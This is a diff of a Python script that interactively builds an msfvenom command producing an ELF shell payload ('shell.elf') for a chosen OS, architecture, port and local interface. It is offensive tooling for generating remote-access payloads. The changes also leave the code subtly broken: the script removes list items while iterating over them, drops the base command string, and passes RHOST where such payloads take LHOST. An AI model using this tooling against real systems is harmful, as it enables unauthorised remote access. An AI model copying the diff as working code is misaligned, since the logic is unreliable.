@@ -19,10 +19,6 @@ if not platform.system() == "Linux":
     print(f"{platform.system()} detected, this script only runs on linux, exiting...")
     sys.exit(1)
 
-# Base msfvenom command; payload components are appended by user selections.
-command = "msfvenom -p"
-
-
 def user_choice(options, prompt):
     """Prompt the user to choose from a list of options and extend the command.
 
@@ -93,27 +89,13 @@ options = range(1,65535)
 port = user_choice(options, "Enter your desired port: ")
 
 # Step 5: List available network interfaces and let the user pick one with an IPv4 address.
-interfaces = os.listdir("/sys/class/net/")
-for index, item in enumerate(interfaces, start=1):
+options = os.listdir("/sys/class/net/")
+for index, item in enumerate(options, start=1):
     ip = get_ip(item)
-    if ip:
-        print(f"{index}: {item}")
-
-while True:
-    try:
-        user_input = int(input("Enter your choice: "))
-        # Validate the menu selection before attempting to resolve an IP address.
-        if 1 <= user_input <= len(interfaces):
-            chosen_iface = interfaces[user_input - 1]
-            ip = get_ip(chosen_iface)
-            if ip:
-                # Only accept interfaces that have a usable IPv4 address.
-                break
-            print(f"Interface '{chosen_iface}' has no IPv4 address. Please choose another.")
-        else:
-            print(f"Input not ok! Try entering a number from 1-{len(interfaces)}")
-    except ValueError:
-        print(f"Input not ok! Try entering a number from 1-{len(interfaces)}")
+    if not ip:
+        options.remove(item)
+choice = user_choice(options, "Choose your interface: ")
+ip = get_ip(options[choice])
 
 # Build the final msfvenom command with the selected host/port and output file.
 command = f"msfvenom -p {operating_system}/{architecture}/{payload} RHOST={ip} LPORT={port} -f elf > shell.elf"
